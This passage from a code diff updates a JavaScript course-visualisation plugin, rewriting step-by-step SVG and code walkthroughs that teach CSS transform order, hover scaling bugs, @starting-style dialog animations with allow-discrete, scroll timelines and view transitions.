+                    "Wrap the anchor rules in <code>@supports</code>. In repeated rows, <code>anchor-scope</code> stops every card from tethering to the same avatar."],
+                [rule({ 1: "is-done", 2: "is-done", 3: "is-done", 4: "is-done", 5: "is-done", 6: "is-done" }),
+                    "<b>Conclusion.</b> Reset the defaults, set the anchor insets and width, and add <code>flip-block</code>: a tethered menu with no positioning JavaScript."],
             ]);
         },
     };
@@ -3269,6 +3173,8 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
         scene,
         rowHTML,
         stackHTML,
+        capHTML,
+        codeHTML,
     } = api;
 
     const layoutStageSVG = (W, H, outerLabel, boxes) => {
@@ -3281,374 +3187,450 @@ window.COURSE_VIZ_PLUGINS.push((api) => {
 
     const trace = (steps) => steps.map((st) => ({ stage: st.stage, note: st.note }));
 
+    /* Like rowHTML, but a chip marked "is-bad" is red without the strike-through of .chip.is-out. */
+    const factRow = (label, items) =>
+        rowHTML(
+            label,
+            `<div class="chips">${items
+                .map((it) =>
+                    it.c === "is-bad"
+                        ? `<span class="pane-item is-out">${esc(it.t)}</span>`
+                        : `<span class="chip${it.c ? ` ${it.c}` : ""}">${esc(it.t)}</span>`
+                )
+                .join("")}</div>`
+        );
+
+    /* Frame list from [stage, note] pairs (Topics 30-33) */
+    const duo = (list) => list.map(([stage, note]) => ({ stage, note }));
+    const card = (title, items) => panesHTML([{ title, items: items.map(([text, cls]) => ({ text, cls })) }]);
+    const draw = (H, boxes, caps = [], extra = "") =>
+        svgHTML(
+            760,
+            H,
+            extra +
+            boxes.map((b) => boxHTML(b[0], b[1], b[2], b[3], b[4], b[5] || "n-idle")).join("") +
+            caps.map((c) => capHTML(c[0], c[1], c[2], c[3] || "middle")).join("")
+        );
+
+    /* Screen plane for transforms: the start centre is at (300, 60); 100px is drawn as 140 units */
+    const plane = (pos, axis, cap, state = "n-act") => {
+        const [px, py] = [300 + pos[0] * 1.4, 60 + pos[1] * 1.4];
+        const [ax, ay] = axis === "down" ? [px, py + 62] : [px + 92, py];
+        const sx = axis === "down" ? px : px + 46;
+        const sy = axis === "down" ? py + 20 : py;
+        return draw(
+            285,
+            [[px - 45, py - 18, 90, 36, "box", state]],
+            [[380, 16, cap], [px - 55, py + 4, `(${pos[0]}, ${pos[1]})`, "end"], [ax + 8, ay + (axis === "down" ? 12 : -8), "local +X", "start"]],
+            arrowHTML(sx, sy, ax, ay, "e-act")
+        );
+    };
+
     VIZ["t30-transforms-3d"] = {
         title: "Transform Matrix Non-Commutativity: translateX -> rotate vs rotate -> translateX",
-        legend: [["lg-act", "transforming local axes"], ["lg-done", "final (x, y) screen coordinate"]],
+        legend: [["lg-act", "current position and local axis"], ["lg-done", "final screen position"]],
         options: [
             { value: "tr-rot", label: "translateX(100px) rotate(90deg) -> Lands at (100, 0)" },
             { value: "rot-tr", label: "rotate(90deg) translateX(100px) -> Lands at (0, 100)!" },
         ],
         build(opt = "tr-rot") {
+            const threeD = card("3D flip card checklist", [["scene: perspective: 1000px", "is-act"], ["rotating card: transform-style: preserve-3d", "is-act"], ["both faces: backface-visibility: hidden", "is-act"], ["back face: rotateY(180deg)", "is-done"]]);
+            const threeNote = "In 3D, <code>+Z</code> points at you. Without <code>perspective</code>, <code>rotateY(45deg)</code> looks like a flat squash, and without <code>preserve-3d</code> children are flattened.";
             if (opt === "rot-tr") {
-                return trace([
-                    {
-                        stage: layoutStageSVG(760, 146, "Start at Origin (0, 0) — Local +X Points Right", [
-                            { x: 60, y: 32, w: 140, h: 36, label: "Box @ (0, 0)", state: "n-act" },
-                        ]),
-                        note: "Initial state: Element sits at <code>(0, 0)</code> with local <code>+X</code> pointing horizontally right.",
-                    },
-                    {
-                        stage: rowHTML("Op 1: rotate(90deg)", [{ t: "Spins local coordinate frame 90deg clockwise -> local +X now points DOWN (+Y)!", c: "is-act" }]),
-                        note: "Step 1: Because <code>rotate(90deg)</code> appears FIRST, the element's local X-axis rotates <code>90°</code> to point straight down!",
-                    },
-                    {
-                        stage: layoutStageSVG(760, 146, "Op 2: translateX(100px) Marches Along Rotated Local +X -> Straight Down to (0, 100)!", [
-                            { x: 60, y: 92, w: 140, h: 36, label: "Final @ (0, 100)!", state: "n-done" },
-                        ]),
-                        note: "Step 2: Moving <code>+100px</code> along local <code>X</code> marches vertically down to screen coordinates <code>(0, 100)</code>!",
-                    },
-                    {
-                        stage: rowHTML("Individual Props Rule", [{ t: "Standalone translate + rotate + scale ALWAYS apply translate FIRST!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Matrix multiplication is non-commutative; standalone CSS <code>translate</code>, <code>rotate</code>, and <code>scale</code> avoid order surprises.",
-                    },
+                const code = codeHTML([".box { transform: rotate(90deg) translateX(100px); }"], { 0: "is-act" });
+                return duo([
+                    [plane([0, 0], "right", "Layout has placed the box; offset = (0, 0)"),
+                        "The box starts at offset <code>(0, 0)</code>. Its local <code>+X</code> axis points right, and screen <code>+Y</code> points down."],
+                    [code,
+                        "The same two functions in the other order. Read them left to right as changes to the box's own axes."],
+                    [plane([0, 0], "down", "rotate(90deg): turns in place"),
+                        "First <code>rotate(90deg)</code> turns the box clockwise. Its local <code>+X</code> now points <b>down</b>."],
+                    [plane([0, 50], "down", "translateX(100px): halfway along local +X"),
+                        "Now <code>translateX(100px)</code> moves along the <b>local</b> X axis, so the box travels down the screen."],
+                    [plane([0, 100], "down", "Final position (0, 100)", "n-done"),
+                        "The box ends at <code>(0, 100)</code>, not <code>(100, 0)</code>."],
+                    [card("Layout does not change", [["neighbours move by 0px", "is-done"], ["transform is applied after layout", "is-done"]]),
+                        "Only the painted picture moves. The space reserved for the box stays at its original place."],
+                    [codeHTML([".box {", "    translate: 100px;", "    rotate: 90deg;", "}"], { 1: "is-act", 2: "is-act" }),
+                        "The separate properties have a fixed order: <code>translate</code>, then <code>rotate</code>, then <code>scale</code>, then <code>transform</code>. This always lands at <code>(100, 0)</code>."],
+                    [plane([100, 0], "down", "Individual properties: translate first", "n-done"),
+                        "<b>Conclusion.</b> Order matters inside <code>transform</code>: here it lands at <code>(0, 100)</code>. The individual properties use one fixed order."],
                 ]);
             }
-            return trace([
-                {
-                    stage: layoutStageSVG(760, 146, "Start at Origin (0, 0) — Local +X Points Right", [
-                        { x: 60, y: 46, w: 140, h: 36, label: "Box @ (0, 0)", state: "n-act" },
-                    ]),
-                    note: "Initial state: Element starts at <code>(0, 0)</code> with unrotated horizontal local <code>+X</code>.",
-                },
-                {
-                    stage: layoutStageSVG(760, 146, "Op 1: translateX(100px) Slides Right Along Horizontal X -> (100, 0)", [
-                        { x: 340, y: 46, w: 140, h: 36, label: "Moved -> (100, 0)", state: "n-act" },
-                    ]),
-                    note: "Step 1: Translating first moves the origin <code>100px</code> right to <code>(100, 0)</code>.",
-                },
-                {
-                    stage: layoutStageSVG(760, 146, "Op 2: rotate(90deg) Spins In Place Around New Center (100, 0)!", [
-                        { x: 340, y: 46, w: 140, h: 36, label: "Rotated 90deg @ (100, 0)!", state: "n-done" },
-                    ]),
-                    note: "Step 2: Rotating second spins the box in place at <code>(100, 0)</code>.",
-                },
-                {
-                    stage: rowHTML("3D Space Checklist", [{ t: "Parent perspective: 1000px + rotor preserve-3d + faces backface-visibility: hidden", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Left-to-right <code>translateX(100px) rotate(90deg)</code> lands at <code>(100, 0)</code>, whereas reversing them lands at <code>(0, 100)</code>!",
-                },
+            return duo([
+                [plane([0, 0], "right", "Layout has placed the box; offset = (0, 0)"),
+                    "The box starts at offset <code>(0, 0)</code>. Its local <code>+X</code> axis points right, and screen <code>+Y</code> points down."],
+                [codeHTML([".box { transform: translateX(100px) rotate(90deg); }"], { 0: "is-act" }),
+                    "Read the functions left to right. Each one works in the box's own coordinate system."],
+                [plane([50, 0], "right", "translateX(100px): halfway"),
+                    "First <code>translateX(100px)</code> slides the box along <code>+X</code>, still horizontal."],
+                [plane([100, 0], "right", "Origin has moved to (100, 0)"),
+                    "The box and its axes are now at <code>(100, 0)</code>."],
+                [plane([100, 0], "down", "rotate(90deg): spins around its own centre", "n-done"),
+                    "Then <code>rotate(90deg)</code> spins it in place. It ends at <code>(100, 0)</code>, with local <code>+X</code> pointing down."],
+                [card("Layout does not change", [["neighbours move by 0px", "is-done"], ["transform is applied after layout", "is-done"]]),
+                    "Neighbouring elements never move. The transform only changes how this box is drawn."],
+                [threeD, threeNote],
+                [plane([100, 0], "down", "translateX then rotate: (100, 0)", "n-done"),
+                    "<b>Conclusion.</b> <code>translateX(100px) rotate(90deg)</code> lands at <code>(100, 0)</code>. Reversing the two lands at <code>(0, 100)</code>."],
             ]);
         },
     };
 
     VIZ["q30-transform-order-3d"] = {
         title: "Centered Button Hover Bug: Overwriting transform vs Standalone translate + scale",
-        legend: [["lg-out", "translate(-50%,-50%) wiped out!"], ["lg-done", "independent translate + scale"]],
+        legend: [["lg-out", "off center"], ["lg-done", "centered"], ["lg-act", "pointer / state change"]],
         options: [
             { value: "individual", label: "Optimal: translate: -50% -50% + :hover { scale: 1.08 }" },
             { value: "overwrite", label: "Baseline Bug: :hover { transform: scale(1.08) }" },
         ],
         build(opt = "individual") {
+            /* 120x44 button on a video; (380, 110) is the centre of the video */
+            const video = (dx, dy, w, h, label, state, cap) =>
+                draw(230, [[380 + dx - w / 2, 110 + dy - h / 2, w, h, label, state]], [[380, 18, cap], [380, 214, "+ marks the centre of the video"], [380, 114, "+"]].slice(0, state === "n-done" ? 2 : 3), bandHTML(200, 30, 360, 164, "video"));
             if (opt === "overwrite") {
-                return trace([
-                    {
-                        stage: rowHTML("Resting State", [{ t: ".play-btn { top:50%; left:50%; transform: translate(-50%, -50%) }", c: "is-done" }]),
-                        note: "Resting button sits dead-center over the video thumbnail.",
-                    },
-                    {
-                        stage: rowHTML("User Hovers Button", [{ t: ".play-btn:hover { transform: scale(1.08) } -> REPLACES entire transform!", c: "is-out" }]),
-                        note: "Because <code>transform</code> is a single property, setting <code>scale(1.08)</code> erases <code>translate(-50%, -50%)</code>!",
-                    },
-                    {
-                        stage: rowHTML("Visual Glitch", [{ t: "Button jumps +60px right & +22px down (and flickers in/out of hover)!", c: "is-out" }]),
-                        note: "Jumping away from the cursor immediately triggers <code>mouseleave</code>, causing violent hover oscillation!",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Use standalone CSS translate and scale properties!", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Never overwrite a shared positioning <code>transform</code> inside a hover/active state rule.",
-                    },
+                const code = (marks) => codeHTML([".play-btn {", "    top: 50%; left: 50%;", "    transform: translate(-50%, -50%);", "}", ".play-btn:hover {", "    transform: scale(1.08);", "}"], marks);
+                return duo([
+                    [video(60, 22, 120, 44, "Play Demo", "n-act", "top: 50%; left: 50% only"),
+                        "<code>top</code> and <code>left</code> put the button's top-left corner at the centre, so the <code>120x44</code> button sits <code>60px</code> right and <code>22px</code> down."],
+                    [video(0, 0, 120, 44, "Play Demo", "n-done", "translate(-50%, -50%) applied"),
+                        "<code>translate(-50%, -50%)</code> shifts it back by half its own size. Resting state: dead centre."],
+                    [code({ 5: "is-act" }),
+                        "The hover rule sets <code>transform</code> again, this time to <code>scale(1.08)</code>."],
+                    [card("Cascade: one property, one winner", [["transform: translate(-50%, -50%)", "is-out"], ["transform: scale(1.08)", "is-act"]]),
+                        "<code>transform</code> is a single property. The hover value <b>replaces</b> the whole list, so the translate is gone."],
+                    [video(60, 22, 130, 48, "Play Demo", "n-out", "Hovered: jumps down and right"),
+                        "The button jumps <code>60px</code> right and <code>22px</code> down, and grows by <code>8%</code>."],
+                    [video(60, 22, 130, 48, "pointer outside", "n-out", "The pointer may no longer be over it"),
+                        "If the pointer is now outside the button, hover ends and it jumps back. Then hover starts again: flicker."],
+                    [codeHTML([".play-btn:hover {", "    transform: translate(-50%, -50%) scale(1.08);", "}"], { 1: "is-cmp" }),
+                        "Repeating the translate would work, but every state rule must then copy the positioning value."],
+                    [codeHTML([".play-btn       { translate: -50% -50%; }", ".play-btn:hover { scale: 1.08; }"], { 0: "is-done", 1: "is-done" }),
+                        "<b>Conclusion.</b> Keep centring in <code>translate</code> and hover effects in <code>scale</code>, so one state cannot erase the other."],
                 ]);
             }
-            return trace([
-                {
-                    stage: rowHTML("1. Positioning Property", [{ t: ".play-btn { inset: 50% auto auto 50%; translate: -50% -50%; scale: 1 }", c: "is-done" }]),
-                    note: "Step 1: Centering lives exclusively in the standalone <code>translate</code> property.",
-                },
-                {
-                    stage: rowHTML("2. Hover State", [{ t: ".play-btn:hover { scale: 1.08 } -> translate stays -50% -50% untouched!", c: "is-done" }]),
-                    note: "Step 2: Hovering mutates ONLY <code>scale</code>; the browser composes <code>translate → rotate → scale</code> on the GPU!",
-                },
-                {
-                    stage: rowHTML("3. Active Press State", [{ t: ".play-btn:active { scale: 0.96 } -> crisp tactile press around center", c: "is-done" }]),
-                    note: "Step 3: Pressing scales smoothly to <code>0.96</code> with zero coordinate shift.",
-                },
-                {
-                    stage: rowHTML("3D Preserve Reminder", [{ t: "On 3D flip cards, keep overflow:clip on .face (never on preserve-3d wrapper!)", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Standalone <code>translate</code>, <code>rotate</code>, and <code>scale</code> compose cleanly across base, hover, and active rules.",
-                },
+            const code = (marks) => codeHTML([".play-btn {", "    inset-block-start: 50%; inset-inline-start: 50%;", "    translate: -50% -50%;", "    scale: 1;", "    transition: scale 160ms;", "}", ".play-btn:hover  { scale: 1.08; }", ".play-btn:active { scale: 0.96; }"], marks);
+            return duo([
+                [video(60, 22, 120, 44, "Play Demo", "n-act", "Insets 50% 50%: corner at the centre"),
+                    "The two insets put the button's top-left corner at the centre of the video."],
+                [code({ 2: "is-act" }),
+                    "Centring lives in its own property: <code>translate: -50% -50%</code>."],
+                [video(0, 0, 120, 44, "Play Demo", "n-done", "Resting: centred"),
+                    "The button moves back by <code>60px</code> and <code>22px</code> and sits dead centre."],
+                [code({ 6: "is-act" }),
+                    "Hover changes only <code>scale</code>. No rule touches <code>translate</code>."],
+                [video(0, 0, 130, 48, "Play Demo", "n-done", "Hover: scale 1.08"),
+                    "The button grows around its centre and stays centred under the pointer."],
+                [video(0, 0, 115, 42, "Play Demo", "n-done", "Active: scale 0.96"),
+                    "While pressed, <code>scale: 0.96</code> shrinks it slightly. The centre does not move."],
+                [card("Composed in a fixed order", [["1. translate: -50% -50%", "is-done"], ["2. rotate: none", ""], ["3. scale: current state value", "is-act"], ["4. transform: none", ""]]),
+                    "The browser combines <code>translate</code>, <code>rotate</code>, <code>scale</code> and then <code>transform</code>, so each can be set by a different rule."],
+                [code({ 2: "is-done", 6: "is-done", 7: "is-done" }),
+                    "<b>Conclusion.</b> Separate <code>translate</code> and <code>scale</code> properties let base, hover and active states work together."],
             ]);
         },
     };
 
     VIZ["t31-starting-style-keyframes"] = {
         title: "Animating display: none & Top Layer With @starting-style + allow-discrete",
-        legend: [["lg-act", "seeding / interpolating"], ["lg-done", "visible in Top Layer"], ["lg-cmp", "discrete flip at end"]],
+        legend: [["lg-act", "changing now"], ["lg-done", "settled value"], ["lg-cmp", "discrete value waiting"]],
         build() {
-            return trace([
-                {
-                    stage: rowHTML("1. Closed Resting", [{ t: "display: none; opacity: 0; scale: 0.95 (0 Render-Tree boxes)", c: "is-cmp" }]),
-                    note: "Closed state: <code>&lt;dialog&gt;</code> is absent from the Render Tree (<code>display: none</code>).",
-                },
-                {
-                    stage: rowHTML("2. showModal() Frame 0", [{ t: "@starting-style seeds { opacity: 0; scale: 0.95 } into first Render box!", c: "is-act" }]),
-                    note: "Entry frame 0: <code>@starting-style</code> (declared AFTER <code>dialog[open]</code>!) gives the newly created box an initial state to transition from!",
-                },
-                {
-                    stage: rowHTML("3. Entry 0ms..200ms", [{ t: "GPU interpolates opacity 0 -> 1 & scale 0.95 -> 1 smoothly!", c: "is-done" }]),
-                    note: "Entry motion: Both dialog and <code>::backdrop</code> fade in smoothly over <code>200ms</code>.",
-                },
-                {
-                    stage: rowHTML("4. close() 0ms..200ms", [{ t: "display 200ms allow-discrete + overlay 200ms allow-discrete hold Top Layer!", c: "is-act" }]),
-                    note: "Exit motion: <code>allow-discrete</code> delays flipping <code>display</code> and <code>overlay</code> until <code>200ms</code> expires while <code>opacity</code> fades <code>1 → 0</code>!",
-                },
-                {
-                    stage: rowHTML("5. close() @ 200ms", [{ t: "opacity reaches 0 -> display flips to none & exits Top Layer cleanly!", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> <code>@starting-style</code> + <code>display</code>/<code>overlay allow-discrete</code> animate native modals in and out with zero JS timers.",
-                },
+            const state = (time, display, layer, opacity, scale, cls = ["", "", "", ""]) =>
+                card(time, [[`display: ${display}`, cls[0]], [`Top Layer: ${layer}`, cls[1]], [`opacity: ${opacity}`, cls[2]], [`scale: ${scale}`, cls[3]]]);
+            return duo([
+                [state("Closed", "none", "no", "0", "0.95"),
+                    "A closed <code>&lt;dialog&gt;</code> has <code>display: none</code>, so it has no box at all."],
+                [state("showModal(), the naive way", "block", "yes", "1", "1", ["is-act", "is-act", "is-out", "is-out"]),
+                    "Without extra rules the new box has no earlier style to start from. It appears at full opacity at once."],
+                [codeHTML(["dialog[open] { opacity: 1; scale: 1; }", "@starting-style {", "    dialog[open] { opacity: 0; scale: 0.95; }", "}"], { 2: "is-act" }),
+                    "<code>@starting-style</code> gives the values to start from on the first frame. Write it <b>after</b> the <code>[open]</code> rule, because both have equal specificity."],
+                [state("Open: first frame", "block", "yes", "0", "0.95", ["is-done", "is-done", "is-act", "is-act"]),
+                    "The box enters the render tree in the Top Layer with <code>opacity: 0</code> and <code>scale: 0.95</code>."],
+                [state("Open: 0 to 200ms", "block", "yes", "0 to 1", "0.95 to 1", ["is-done", "is-done", "is-act", "is-act"]),
+                    "The <code>transition</code> moves opacity and scale to their open values over <code>200ms</code>."],
+                [codeHTML(["transition:", "    opacity 200ms,", "    scale 200ms,", "    overlay 200ms allow-discrete,", "    display 200ms allow-discrete;"], { 3: "is-act", 4: "is-act" }),
+                    "Closing needs <code>allow-discrete</code>. It lets <code>display</code> and <code>overlay</code> (Top Layer) take part in the transition."],
+                [state("close(): 0 to 200ms", "block (held)", "yes (held)", "1 to 0", "1 to 0.95", ["is-cmp", "is-cmp", "is-act", "is-act"]),
+                    "After <code>close()</code> the values fade out, while <code>display</code> and the Top Layer are kept until the time is over."],
+                [state("At 200ms", "none", "no", "0", "0.95", ["is-done", "is-done", "is-done", "is-done"]),
+                    "Only now do <code>display</code> and <code>overlay</code> flip. The box leaves the render tree after it is already invisible."],
+                [card("Same toolbox", [["@keyframes + fill-mode backwards: staggered entries", ""], ["linear(): spring-like curves", ""], ["steps(): frame-by-frame jumps", ""]]),
+                    "For repeated or multi-step motion use <code>@keyframes</code>. <code>linear()</code> and <code>steps()</code> shape the timing."],
+                [state("Reopened and closed again", "follows [open]", "follows [open]", "eases both ways", "eases both ways", ["is-done", "is-done", "is-done", "is-done"]),
+                    "<b>Conclusion.</b> <code>@starting-style</code> animates the entry and <code>allow-discrete</code> on <code>display</code> and <code>overlay</code> animates the exit, with no JavaScript timers."],
             ]);
         },
     };
 
     VIZ["q31-dialog-discrete-anim"] = {
         title: "Dialog Exit Bugs: Missing overlay allow-discrete vs Complete Discrete Pair",
-        legend: [["lg-out", "snaps / clips during exit"], ["lg-done", "smooth 200ms Top-Layer enter & exit"]],
+        legend: [["lg-out", "snaps or clips"], ["lg-done", "smooth step"], ["lg-act", "changing now"]],
         options: [
             { value: "complete", label: "Optimal: @starting-style After [open] + display & overlay allow-discrete" },
             { value: "snap", label: "Baseline: Naive transition: opacity 200ms Alone" },
         ],
         build(opt = "complete") {
+            const line = (cap, marks) =>
+                timelineHTML(760, marks.map(([label, items]) => ({ label, marks: items })), [{ at: 0, label: "0ms" }, { at: 0.5, label: "100ms" }, { at: 1, label: "200ms" }]) + card(cap[0], [[cap[1], cap[2]]]);
+            const full = (label, state) => [{ at: 0, width: 1, label, state }];
             if (opt === "snap") {
-                return trace([
-                    {
-                        stage: rowHTML("Open Triggered", [{ t: "No @starting-style -> jumps straight to opacity: 1 on frame 0 (SNAP!)", c: "is-out" }]),
-                        note: "Without <code>@starting-style</code>, a newly inserted Render-Tree box has no 'before' styles to transition from.",
-                    },
-                    {
-                        stage: rowHTML("Close Triggered @ 0ms", [{ t: "display flips to none at t = 0ms -> vanishes instantaneously (SNAP!)", c: "is-out" }]),
-                        note: "Default discrete transitions flip <code>display: block → none</code> at <code>0%</code>, destroying the box before opacity even starts fading.",
-                    },
-                    {
-                        stage: rowHTML("Partial Fix Trap", [{ t: "Adding display allow-discrete WITHOUT overlay drops ::backdrop at t = 0ms!", c: "is-out" }]),
-                        note: "Forgetting <code>overlay 200ms allow-discrete</code> ejects the fading dialog from the Top Layer prematurely.",
-                    },
-                    {
-                        stage: rowHTML("fix", [{ t: "Pair @starting-style (after [open]) with BOTH display & overlay allow-discrete", c: "is-done" }]),
-                        note: "<b>Conclusion.</b> Top-Layer discrete exits require keeping both <code>display</code> and <code>overlay</code> alive for the full duration.",
-                    },
+                const code = (marks) => codeHTML([".dlg-snap { opacity: 0; transition: opacity 200ms ease; }", ".dlg-snap[open] { opacity: 1; }"], marks);
+                return duo([
+                    [code({}),
+                        "Only <code>opacity</code> has a transition. There is no <code>@starting-style</code> and no <code>allow-discrete</code>."],
+                    [card("showModal()", [["before: display: none, no box", ""], ["after: display: block, opacity: 1", "is-act"], ["no earlier style to start from", "is-out"]]),
+                        "The box is new, so there is nothing to transition from. The dialog snaps open."],
+                    [code({ 1: "is-act" }),
+                        "On <code>close()</code> the <code>[open]</code> rule stops matching and opacity heads back to <code>0</code>."],
+                    [line(["close()", "display: none applies at 0ms, so the fade is never seen", "is-out"], [["display", full("none", "n-out")], ["opacity", full("fade not visible", "n-idle")]]),
+                        "But <code>display</code> changes to <code>none</code> immediately. The dialog vanishes before the fade can show."],
+                    [codeHTML(["transition:", "    opacity 200ms,", "    display 200ms allow-discrete;", "    /* overlay missing */"], { 2: "is-act", 3: "is-out" }),
+                        "A partial fix delays only <code>display</code>."],
+                    [line(["Partial fix", "leaves the Top Layer at 0ms: ::backdrop is lost, page content may cover it", "is-out"], [["display", full("block", "n-done")], ["overlay", full("none", "n-out")]]),
+                        "Without <code>overlay</code> the dialog leaves the Top Layer at once. It fades without its backdrop and can be covered or clipped."],
+                    [codeHTML(["@starting-style { .dlg[open] { opacity: 0; } }", ".dlg[open] { opacity: 1; }  /* later: wins */"], { 0: "is-out", 1: "is-act" }),
+                        "Another trap: <code>@starting-style</code> written <b>before</b> <code>[open]</code> loses to it, so the entry still snaps."],
+                    [card("All four pieces", [["@starting-style after the [open] rule", "is-done"], ["opacity transition", "is-done"], ["display allow-discrete", "is-done"], ["overlay allow-discrete", "is-done"]]),
+                        "<b>Conclusion.</b> A smooth dialog needs a starting style for entry, and both <code>display</code> and <code>overlay</code> with <code>allow-discrete</code> for exit."],
                 ]);
             }
-            return trace([
-                {
-                    stage: rowHTML("1. Source Order Check", [{ t: ".dlg[open] { opacity: 1 } FIRST -> @starting-style { .dlg[open] { opacity: 0 } } SECOND", c: "is-done" }]),
-                    note: "Step 1: Placing <code>@starting-style</code> after <code>.dlg[open]</code> ensures initial-frame styles win at equal specificity.",
-                },
-                {
-                    stage: rowHTML("2. Open (0..200ms)", [{ t: "Dialog & ::backdrop fade/scale smoothly in Top Layer", c: "is-done" }]),
-                    note: "Step 2: Opening <code>showModal()</code> glides from <code>0.95 → 1.0</code> scale.",
-                },
-                {
-                    stage: rowHTML("3. Close (0..200ms)", [{ t: "overlay 200ms allow-discrete keeps dialog + ::backdrop in Top Layer during fade!", c: "is-done" }]),
-                    note: "Step 3: Pressing <code>Escape</code> or clicking Cancel fades smoothly with zero clipping or premature backdrop drop.",
-                },
-                {
-                    stage: rowHTML("4. Rapid Toggle Safe", [{ t: "Re-opening mid-close reverses smoothly (0 JS setTimeout race bugs!)", c: "is-done" }]),
-                    note: "<b>Conclusion.</b> Pure-CSS discrete transitions eliminate flaky JS <code>closing</code>-class state machines.",
-                },
+            const code = (marks) => codeHTML([".dlg { opacity: 0; scale: 0.95; }", ".dlg[open] { opacity: 1; scale: 1; }", "@starting-style {", "    .dlg[open] { opacity: 0; scale: 0.95; }", "}"], marks);
+            return duo([
+                [code({ 0: "is-act" }),
+                    "The closed rule is also the target of the exit: <code>opacity: 0; scale: 0.95</code>."],
+                [code({ 1: "is-done", 3: "is-act" }),
+                    "<code>@starting-style</code> comes after <code>.dlg[open]</code>, so it wins on the very first frame."],
+                [codeHTML(["transition: opacity 200ms, scale 200ms,", "    overlay 200ms allow-discrete,", "    display 200ms allow-discrete;"], { 1: "is-act", 2: "is-act" }),
+                    "The dialog and its <code>::backdrop</code> both transition <code>overlay</code> and <code>display</code> discretely."],
+                [line(["showModal()", "starts at opacity 0 and scale 0.95", "is-act"], [["display", full("block", "n-done")], ["overlay", full("top layer", "n-done")], ["opacity", full("0 to 1", "n-act")]]),
+                    "Opening: the box is in the Top Layer at once, and opacity and scale rise over <code>200ms</code>."],
+                [card("Open", [["opacity: 1, scale: 1", "is-done"], ["::backdrop rgb(5 8 12 / 0.72)", "is-done"]]),
+                    "The dialog and its dimmed backdrop are fully visible."],
+                [line(["close() or Escape", "display and overlay are held until 200ms", "is-done"], [["display", full("block, held", "n-cmp")], ["overlay", full("top layer, held", "n-cmp")], ["opacity", full("1 to 0", "n-act")]]),
+                    "Closing: the fade runs while the dialog and backdrop stay in the Top Layer."],
+                [card("At 200ms", [["display: none", "is-done"], ["dialog and ::backdrop leave the Top Layer", "is-done"]]),
+                    "Both discrete values flip only after the dialog is already invisible."],
+                [card("Reopen during the fade", [["the transition turns back from the current value", "is-done"], ["no setTimeout or closing class", "is-done"]]),
+                    "<b>Conclusion.</b> Entry and exit are pure CSS: <code>@starting-style</code> after <code>[open]</code>, plus <code>display</code> and <code>overlay</code> with <code>allow-discrete</code>."],
             ]);
         },
     };
 
     VIZ["t32-scroll-view-transitions"] = {
         title: "Off-Main-Thread Scroll Timelines & View Transition Snapshot Morphing",
-        legend: [["lg-act", "capturing / scrolling"], ["lg-done", "compositor-interpolated morph"]],
+        legend: [["lg-act", "capturing or scrolling"], ["lg-done", "animated result"]],
         build() {
-            return trace([
-                {
-                    stage: rowHTML("1. scroll(root block)", [{ t: "Scroll 0% -> 50% -> 100% maps directly to scaleX(0 -> 0.5 -> 1) on GPU!", c: "is-done" }]),
-                    note: "Scroll Progress Timeline: Reading progress bar runs on the compositor thread — zero JS <code>scroll</code> listeners!",
-                },
-                {
-                    stage: rowHTML("2. startViewTransition()", [{ t: "Browser freezes raster snapshot ::view-transition-old(album-art-1)", c: "is-act" }]),
-                    note: "View Transition Step 1: Browser captures the outgoing thumbnail's pixel bitmap and bounding box.",
-                },
-                {
-                    stage: rowHTML("3. DOM Callback Mutates", [{ t: "DOM updates behind curtain -> captures live ::view-transition-new(album-art-1)", c: "is-act" }]),
-                    note: "View Transition Step 2: Incoming detail hero renders; browser builds Top-Layer <code>::view-transition-group(album-art-1)</code>.",
-                },
-                {
-                    stage: layoutStageSVG(760, 128, "4. ::view-transition-group Morphs (x, y, width, height) While Old/New Crossfade!", [
-                        { x: 50, y: 40, w: 120, h: 64, label: "Old Thumb (160x160)", state: "n-act" },
-                        { x: 430, y: 28, w: 280, h: 86, label: "New Detail Hero (420x280)", state: "n-done" },
-                    ]),
-                    note: "<b>Conclusion.</b> Scroll timelines drive scroll-linked motion off the main thread, while unique <code>view-transition-name</code> tokens morph routes seamlessly.",
-                },
+            const bar = (pct, cap) =>
+                draw(110, [[80, 40, Math.max(14, 6 * pct), 20, "", "n-done"]], [[380, 22, cap], [80, 88, "0%", "start"], [680, 88, "100%", "end"]], bandHTML(72, 32, 616, 36, ""));
+            const morph = (boxes, cap) => draw(200, boxes, [[380, 18, cap]]);
+            return duo([
+                [bar(0, "scroll position 0: scaleX(0)"),
+                    "A normal <code>@keyframes</code> animation runs on a clock. <code>animation-timeline: scroll()</code> replaces the clock with scroll position."],
+                [bar(50, "halfway down the page: scaleX(0.5)"),
+                    "Halfway down, the animation is at <code>50%</code>. Scrolling back reverses it. No <code>scroll</code> listener is needed."],
+                [bar(100, "end of the page: scaleX(1)"),
+                    "At the bottom it is at <code>100%</code>. Because only <code>transform</code> changes, it can run off the main thread."],
+                [codeHTML(["animation: reveal auto linear both;", "animation-timeline: view();", "animation-range: entry 0% entry 100%;"], { 1: "is-act", 2: "is-act" }),
+                    "<code>view()</code> follows one element through the viewport instead. This range runs only while the element is entering."],
+                [morph([[60, 60, 110, 70, "thumbnail", "n-act"]], "startViewTransition(): capture the old state"),
+                    "Now page changes. The browser takes a snapshot of the element named <code>album-cover</code> before anything is updated."],
+                [codeHTML(["document.startViewTransition(() => {", "    showDetailPage();", "});"], { 1: "is-act" }),
+                    "Your callback updates the DOM. Rendering is held while it runs."],
+                [morph([[60, 60, 110, 70, "old snapshot", "n-act"], [420, 40, 260, 140, "new state (live)", "n-done"]], "capture the new state"),
+                    "The new <code>album-cover</code> is captured with its new position and size."],
+                [codeHTML(["::view-transition", "  ::view-transition-group(album-cover)", "    ::view-transition-image-pair(album-cover)", "      ::view-transition-old(album-cover)", "      ::view-transition-new(album-cover)"], { 1: "is-act" }),
+                    "A temporary pseudo-element tree is built in the Top Layer. The group is what moves and resizes."],
+                [morph([[240, 50, 185, 105, "old fades, new appears", "n-act"]], "the group moves and grows while the images cross-fade"),
+                    "Position and size change step by step while the old image fades out and the new one fades in."],
+                [morph([[420, 40, 260, 140, "detail hero", "n-done"]], "@view-transition { navigation: auto; } does this across pages"),
